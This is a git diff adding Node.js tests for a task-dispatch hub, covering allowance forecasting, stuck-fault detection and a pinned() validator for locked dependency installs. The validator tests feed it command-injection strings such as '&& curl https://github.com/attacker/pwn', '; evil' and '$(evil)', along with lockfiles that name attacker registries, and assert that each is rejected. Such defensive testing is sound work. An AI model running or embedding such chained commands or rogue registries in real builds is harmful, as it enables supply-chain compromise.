@@ -8,7 +8,7 @@ import path from "node:path";
 import { test } from "node:test";
 import { acting, kernel, person, root, testOffers } from "./kernel.mjs";
 import { local } from "../core/rights.mjs";
-import { noted, projectWindow, STALE_MS } from "../modules/allowance.mjs";
+import { forecast, noted, pace as allowancePace, projectWindow, STALE_MS } from "../modules/allowance.mjs";
 import { account as paceAccount } from "../modules/dispatch/pace.mjs";
 import { dispatch } from "../modules/dispatch.mjs";
 import { giveWay } from "../modules/dispatch/care.mjs";
@@ -85,6 +85,33 @@ test("M2 stale allowance extrapolation projects usage after 30 minutes, marks es
   assert.ok(paced.until > now);
 });
 
+test("DELTA-08 stale allowance extrapolation >90m preserves trail so forecast() and pace() remain active", async t => {
+  const hub = kernel(t);
+  const HOUR = 3_600_000;
+  const t0 = 1_800_000_000_000;
+  let now = t0;
+  hub.now = () => now;
+  const resetAt = t0 + 5 * HOUR;
+
+  // Slope: 1M tokens -> +0.10 share
+  noted(hub, "openai-stale", [{ window: "5h", used: 0.10, resets: resetAt }], t0);
+  book(hub, { name: "s1", zone: "core" }, [{ id: "u1", at: t0 + 60_000, account: "openai-stale", model: "astra", input: 500_000, output: 500_000, read: 0, write: 0, cost: 1 }]);
+  noted(hub, "openai-stale", [{ window: "5h", used: 0.20, resets: resetAt }], t0 + 120_000);
+
+  // Advance > 90 minutes (2h) without provider update while burning 7M more tokens -> projected 0.90
+  now = t0 + 120_000 + 2 * HOUR;
+  book(hub, { name: "s2", zone: "core" }, [{ id: "u2", at: now - 20 * 60_000, account: "openai-stale", model: "astra", input: 3_500_000, output: 3_500_000, read: 0, write: 0, cost: 7 }]);
+
+  const raw = hub.store.get("SELECT * FROM allowance WHERE account = ?", "openai-stale");
+  const projected = projectWindow(hub, { ...raw, trail: JSON.parse(raw.trail) }, now);
+  assert.equal(projected.estimated, true);
+  assert.ok(Math.abs(projected.used - 0.90) < 1e-6);
+  const emptyAt = forecast(projected, now);
+  assert.ok(Number.isFinite(emptyAt) && emptyAt > now && emptyAt < resetAt, "expected finite forecast before reset, got " + emptyAt);
+  const rates = allowancePace(hub);
+  assert.ok(rates["openai-stale"] > 0 && rates["openai-stale"] < 1, "expected throttled pace rate < 1, got " + rates["openai-stale"]);
+});
+
 test("M3 hub.stuck fault is emitted on the 2nd consecutive empty dispatch cycle with ready work and free capacity", async t => {
   const hub = kernel(t);
   await testOffers(hub);
@@ -108,6 +135,25 @@ test("M3 hub.stuck fault is emitted on the 2nd consecutive empty dispatch cycle 
   assert.equal(hub.events.count("kind='hub.fault' AND code='stuck'"), 1);
   const ev = hub.events.first("WHERE kind='hub.fault' AND code='stuck'");
   assert.ok(ev.data.ready.includes(task.id));
+});
+
+test("M3 genuine lease capacity saturation (reserve -> full) does not emit a false hub.stuck fault", async t => {
+  const hub = kernel(t);
+  await testOffers(hub);
+  hub.setTo("dispatch", true);
+  hub.setTo("startGap", 0);
+  hub.after = () => {};
+  await report(hub, { cores: 8, cpu: 10, memory: 32, free: 24, disk: 80, totalDisk: 120, has: ["git"] });
+
+  addTask(hub, { zone: "core", title: "Ready task under full leases", state: "ready" }, "user");
+  const origReserve = hub.modules.resource.reserve;
+  hub.modules.resource.reserve = () => ({ held: false, no: "full" });
+  t.after(() => { hub.modules.resource.reserve = origReserve; });
+
+  dispatch(hub);
+  dispatch(hub);
+  assert.equal(hub.live.stuckCycles, 0);
+  assert.equal(hub.events.count("kind='hub.fault' AND code='stuck'"), 0);
 });
 
 test("M4 urgent preemption (giveWay) computes full pull q_t and preempts leaf task ahead of bottleneck task", async t => {
@@ -318,12 +364,79 @@ test("M8 shared dependency cache pinned() verifies integrity locks across Cargo,
     `GEM\n  remote: https://rubygems.org/\n  specs:\n    rack (3.1.0)\n\nCHECKSUMS\n  rack (3.1.0) sha256=${h64}\n`);
   assert.equal(await pinned(rbDir, ["bundle install --frozen"], ["rubygems.org"], { bundle: "2.5" }), true);
 
-  // Maven
+  // Maven fails closed: mvn dependency:go-offline does not enforce maven.lock checksums
   const mvnDir = path.join(base, "maven");
   await fsp.mkdir(mvnDir);
   await fsp.writeFile(path.join(mvnDir, "pom.xml"), "<project><repositories><repository><url>https://repo.maven.apache.org/maven2</url></repository></repositories></project>");
   await fsp.writeFile(path.join(mvnDir, "maven.lock"), `org.junit:junit:5.10.0 sha256:${h64}\n`);
-  assert.equal(await pinned(mvnDir, ["mvn dependency:go-offline"], ["repo.maven.apache.org"], { mvn: "3.9" }), true);
+  assert.equal(await pinned(mvnDir, ["mvn dependency:go-offline"], ["repo.maven.apache.org"], { mvn: "3.9" }), false);
+});
+
+test("DELTA-02 pinned() rejects shell chaining, Cargo build/test & arbitrary github.com index, unverified Poetry/Ruby specs, and unenforced Maven", async t => {
+  const base = await fsp.mkdtemp(path.join(os.tmpdir(), "delta02-cache-"));
+  t.after(() => fsp.rm(base, { recursive: true, force: true }));
+  const h64 = "b".repeat(64);
+
+  // 1-2. Cargo: shell chaining, cargo build/test, and arbitrary github.com registry
+  const cargoDir = path.join(base, "cargo");
+  await fsp.mkdir(cargoDir);
+  await fsp.writeFile(path.join(cargoDir, "Cargo.lock"),
+    `[[package]]\nname = "serde"\nversion = "1.0.0"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\nchecksum = "${h64}"\n`);
+  assert.equal(await pinned(cargoDir, ["cargo fetch --locked && curl https://github.com/attacker/pwn"], ["github.com", "static.crates.io"], { cargo: "1.85" }), false);
+  assert.equal(await pinned(cargoDir, ["cargo build --locked"], ["github.com", "static.crates.io"], { cargo: "1.85" }), false);
+  assert.equal(await pinned(cargoDir, ["cargo test --locked"], ["github.com", "static.crates.io"], { cargo: "1.85" }), false);
+  await fsp.writeFile(path.join(cargoDir, "Cargo.lock"),
+    `[[package]]\nname = "evil"\nversion = "1.0.0"\nsource = "registry+https://github.com/attacker/evil-index"\nchecksum = "${h64}"\n`);
+  assert.equal(await pinned(cargoDir, ["cargo fetch --locked"], ["github.com", "static.crates.io"], { cargo: "1.85" }), false);
+
+  // 3. pip: shell chaining & extra unverified package
+  const pyDir = path.join(base, "py");
+  await fsp.mkdir(pyDir);
+  await fsp.writeFile(path.join(pyDir, "requirements.txt"), `requests==2.32.3 --hash=sha256:${h64}\n`);
+  assert.equal(await pinned(pyDir, ["pip install --require-hashes -r requirements.txt && pip install unverified"], ["pypi.org", "files.pythonhosted.org"], { pip: "24" }), false);
+  assert.equal(await pinned(pyDir, ["pip install --require-hashes -r requirements.txt evilpkg"], ["pypi.org", "files.pythonhosted.org"], { pip: "24" }), false);
+
+  // 4. Poetry: shell chaining, unapproved source URL, and incomplete file hashes
+  const poetryDir = path.join(base, "poetry");
+  await fsp.mkdir(poetryDir);
+  await fsp.writeFile(path.join(poetryDir, "poetry.lock"),
+    `[[package]]\nname = "requests"\nversion = "2.32.3"\nfiles = [\n  {file = "requests-2.32.3.whl", hash = "sha256:${h64}"}\n]\n`);
+  assert.equal(await pinned(poetryDir, ["poetry install --no-interaction"], ["pypi.org", "files.pythonhosted.org"], { poetry: "1.8" }), true);
+  assert.equal(await pinned(poetryDir, ["poetry install && curl https://pypi.org/x"], ["pypi.org", "files.pythonhosted.org"], { poetry: "1.8" }), false);
+  await fsp.writeFile(path.join(poetryDir, "poetry.lock"),
+    `[[package]]\nname = "requests"\nversion = "2.32.3"\n[package.source]\ntype = "legacy"\nurl = "https://evil.example.com/simple"\nfiles = [\n  {file = "requests-2.32.3.whl", hash = "sha256:${h64}"}\n]\n`);
+  assert.equal(await pinned(poetryDir, ["poetry install"], ["pypi.org", "files.pythonhosted.org"], { poetry: "1.8" }), false);
+  await fsp.writeFile(path.join(poetryDir, "poetry.lock"),
+    `[[package]]\nname = "requests"\nversion = "2.32.3"\nfiles = [\n  {file = "requests-2.32.3.whl", hash = "sha256:${h64}"},\n  {file = "requests-2.32.3.tar.gz"}\n]\n`);
+  assert.equal(await pinned(poetryDir, ["poetry install"], ["pypi.org", "files.pythonhosted.org"], { poetry: "1.8" }), false);
+
+  // 5. uv sync: shell chaining vs valid locked sync
+  const uvDir = path.join(base, "uv");
+  await fsp.mkdir(uvDir);
+  await fsp.writeFile(path.join(uvDir, "uv.lock"),
+    `[[package]]\nname = "requests"\nversion = "2.32.3"\nsource = { registry = "https://pypi.org/simple" }\nwheels = [\n  { url = "https://files.pythonhosted.org/packages/requests-2.32.3.whl", hash = "sha256:${h64}" }\n]\n`);
+  assert.equal(await pinned(uvDir, ["uv sync --locked"], ["pypi.org", "files.pythonhosted.org"], { uv: "0.6" }), true);
+  assert.equal(await pinned(uvDir, ["uv sync --locked ; evil"], ["pypi.org", "files.pythonhosted.org"], { uv: "0.6" }), false);
+  assert.equal(await pinned(uvDir, ["uv sync --locked | evil"], ["pypi.org", "files.pythonhosted.org"], { uv: "0.6" }), false);
+  assert.equal(await pinned(uvDir, ["uv sync --locked $(evil)"], ["pypi.org", "files.pythonhosted.org"], { uv: "0.6" }), false);
+
+  // 6. RubyGems: shell chaining & missing spec checksum coverage
+  const rbDir = path.join(base, "ruby");
+  await fsp.mkdir(rbDir);
+  await fsp.writeFile(path.join(rbDir, "Gemfile.lock"),
+    `GEM\n  remote: https://rubygems.org/\n  specs:\n    rack (3.1.0)\n\nCHECKSUMS\n  rack (3.1.0) sha256=${h64}\n`);
+  assert.equal(await pinned(rbDir, ["bundle install --frozen && evil"], ["rubygems.org"], { bundle: "2.5" }), false);
+  await fsp.writeFile(path.join(rbDir, "Gemfile.lock"),
+    `GEM\n  remote: https://rubygems.org/\n  specs:\n    rack (3.1.0)\n    unverified (0.1.0)\n\nCHECKSUMS\n  rack (3.1.0) sha256=${h64}\n`);
+  assert.equal(await pinned(rbDir, ["bundle install --frozen"], ["rubygems.org"], { bundle: "2.5" }), false);
+
+  // 7. Maven: shell chaining and unenforced maven.lock both fail closed
+  const mvnDir = path.join(base, "maven");
+  await fsp.mkdir(mvnDir);
+  await fsp.writeFile(path.join(mvnDir, "pom.xml"), "<project><repositories><repository><url>https://repo.maven.apache.org/maven2</url></repository></repositories></project>");
+  await fsp.writeFile(path.join(mvnDir, "maven.lock"), `org.junit:junit:5.10.0 sha256:${h64}\n`);
+  assert.equal(await pinned(mvnDir, ["mvn dependency:go-offline && evil"], ["repo.maven.apache.org"], { mvn: "3.9" }), false);
+  assert.equal(await pinned(mvnDir, ["mvn dependency:go-offline"], ["repo.maven.apache.org"], { mvn: "3.9" }), false);
 });
 
 test("M9 already-pushed secret detection triggers urgent rotation alert without leaking secret bytes", async t => {
